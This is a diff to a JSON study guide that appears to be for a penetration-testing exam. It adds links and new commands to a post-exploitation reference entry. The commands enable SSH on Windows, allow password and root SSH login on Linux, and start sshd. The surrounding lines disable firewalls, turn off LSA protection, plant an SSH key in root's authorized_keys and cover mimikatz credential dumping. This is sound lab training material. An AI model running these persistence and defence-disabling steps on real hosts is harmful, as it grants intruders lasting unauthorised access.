@@ -16914,6 +16914,10 @@
   ],
   "seeAlso": [
    {
+    "id": "v8-ref-openbox",
+    "label": "admin now? open the box: own user, firewall off, RDP / WinRM / SSH on"
+   },
+   {
     "id": "v3-exam-3",
     "title": "Proof & Screenshot Requirements",
     "why": "what the exam guide requires a proof screenshot to show"
@@ -17033,6 +17037,10 @@
   ],
   "install": "mimikatz is not on the target for you - transfer mimikatz.exe yourself. Kali ships a copy under /usr/share/windows-resources/mimikatz when that package is installed.",
   "seeAlso": [
+   {
+    "id": "v8-ref-openbox",
+    "label": "admin now? open the box: own user, firewall off, RDP / WinRM / SSH on"
+   },
    {
     "id": "v3-sa-postwin",
     "title": "Windows post-exploit — dump creds, check domain, pivot",
@@ -17229,6 +17237,10 @@
    }
   ],
   "seeAlso": [
+   {
+    "id": "v8-ref-openbox",
+    "label": "admin now? open the box: own user, firewall off, RDP / WinRM / SSH on"
+   },
    {
     "id": "v3-exam-3",
     "title": "Proof & Screenshot Requirements",
@@ -17444,7 +17456,12 @@
    }
   ],
   "workflow": true,
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v8-ref-openbox",
+    "label": "admin now? open the box: own user, firewall off, RDP / WinRM / SSH on"
+   }
+  ]
  },
  {
   "id": "v3-sa-retriage",
@@ -18429,6 +18446,10 @@
   ],
   "seeAlso": [
    {
+    "id": "v8-ref-openbox",
+    "label": "admin now? open the box: own user, firewall off, RDP / WinRM / SSH on"
+   },
+   {
     "id": "v3-exam-3",
     "title": "Proof & Screenshot Requirements",
     "why": "what the exam guide requires a proof screenshot to show"
@@ -18679,6 +18700,10 @@
   ],
   "install": "mimikatz is not on the target - transfer mimikatz.exe yourself from /usr/share/windows-resources/mimikatz. The primary route needs nothing on the target at all.",
   "seeAlso": [
+   {
+    "id": "v8-ref-openbox",
+    "label": "admin now? open the box: own user, firewall off, RDP / WinRM / SSH on"
+   },
    {
     "id": "v4-ad-state",
     "title": "Which state am I in?",
@@ -23404,7 +23429,7 @@
  {
   "id": "v8-ref-openbox",
   "phase": "Reference: Shells & Payloads",
-  "title": "Admin on the box - open it wide (firewall, RDP, WinRM, Defender, your own admin)",
+  "title": "Admin on the box - open it wide (firewall, RDP, WinRM, SSH, Defender, your own admin)",
   "env": "windows",
   "kind": "reference",
   "objective": "Turn a fragile SYSTEM or root shell into stable, repeatable access you can come back to all exam: firewall off, RDP and WinRM on, Defender off, a local admin of your own, and the Linux equivalents.",
@@ -23450,6 +23475,10 @@
     "explanation": "LSA protection off (needs a reboot to take effect): mimikatz sekurlsa:: fails with 'Handle on memory' until this is 0"
    },
    {
+    "cmd": "powershell -c \"Add-WindowsCapability -Online -Name OpenSSH.Server~~~~0.0.1.0; Set-Service sshd -StartupType Automatic; Start-Service sshd; New-NetFirewallRule -Name sshd -DisplayName sshd -Protocol TCP -LocalPort 22 -Action Allow -Direction Inbound\"",
+    "explanation": "WINDOWS: OpenSSH server on, so ssh atlas@$IP works from Kali like a Linux box. Add-WindowsCapability needs Windows Update or a feature source - if it errors offline, use RDP / WinRM instead. Already installed on Server 2019+ boxes that show port 22 (MS01 does)"
+   },
+   {
     "cmd": "sudo ufw disable; sudo iptables -F; sudo iptables -P INPUT ACCEPT",
     "explanation": "LINUX root: firewall off, so your forwarded ports and bind shells are reachable"
    },
@@ -23460,6 +23489,14 @@
    {
     "cmd": "mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAA... kali' >> /root/.ssh/authorized_keys && chmod 700 /root/.ssh && chmod 600 /root/.ssh/authorized_keys",
     "explanation": "LINUX root: drop your Kali public key (cat ~/.ssh/id_ed25519.pub) for root login. If sshd says no: sed -i 's/^#\\?PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config && systemctl restart sshd"
+   },
+   {
+    "cmd": "sed -i 's/^#\\?PasswordAuthentication.*/PasswordAuthentication yes/; s/^#\\?PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config && (systemctl restart ssh || systemctl restart sshd || service ssh restart)",
+    "explanation": "LINUX root: password and root login over SSH, then restart whichever name the service has. ssh atlas@$IP or ssh root@$IP with your key from then on"
+   },
+   {
+    "cmd": "systemctl enable --now ssh 2>/dev/null || systemctl enable --now sshd",
+    "explanation": "LINUX root: SSH not running at all - start it and keep it on across reboots"
    },
    {
     "cmd": "net user atlas /delete",
